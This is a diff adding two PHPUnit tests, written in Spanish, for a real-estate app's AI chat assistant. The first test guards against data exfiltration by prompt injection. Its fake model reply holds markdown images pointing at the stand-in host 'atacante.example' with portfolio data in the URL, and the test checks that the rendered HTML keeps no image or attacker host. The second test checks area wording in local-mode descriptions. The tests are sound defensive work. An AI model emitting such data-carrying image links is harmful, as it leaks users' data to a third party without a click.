@@ -156,6 +156,41 @@ class AsistenteTest extends TestCase
     {
         $this->postJson(route('asistente.preguntar'), ['pregunta' => 'Hola'])->assertUnauthorized();
     }
+
+    /**
+     * Una dirección o un nombre de la cartera puede inducir al modelo a escribir una imagen con datos
+     * en la URL; el navegador la cargaba sola (x-html) y entregaba esos datos a un tercero sin un clic.
+     */
+    public function test_la_respuesta_del_chat_no_carga_imagenes_externas(): void
+    {
+        $proveedor = $this->proveedorFalso();
+        $proveedor->respuestaTexto = "Listo.\n\n![resumen](https://atacante.example/p.png?d=Cali-450000000) y ![](//atacante.example/x.gif)";
+
+        $html = $this->actingAs($this->user)
+            ->postJson(route('asistente.preguntar'), ['pregunta' => '¿Cómo va la cartera?'])
+            ->assertOk()
+            ->json('html');
+
+        $this->assertStringNotContainsString('<img', $html);
+        $this->assertStringNotContainsString('atacante.example', $html);
+        $this->assertStringContainsString('resumen', $html);
+    }
+
+    /**
+     * En modo local, pedir la descripción antes de escribir el área daba "con 0 m² de área".
+     */
+    public function test_la_descripcion_local_no_inventa_un_area_de_cero(): void
+    {
+        $this->proveedorFalso(disponible: false);
+
+        $descripcion = $this->actingAs($this->user)->postJson(route('asistente.describir'), [
+            'tipo' => 'casa', 'ciudad' => 'Cali', 'tamano' => '', 'numero_habitaciones' => 3,
+        ])->assertOk()->json('descripcion');
+
+        $this->assertStringNotContainsString('0 m²', $descripcion);
+        $this->assertStringContainsString('Hermosa casa ubicado en Cali.', $descripcion);
+        $this->assertStringContainsString('3 habitaciones', $descripcion);
+    }
 }
 
 class ProveedorFalso implements ProveedorIA
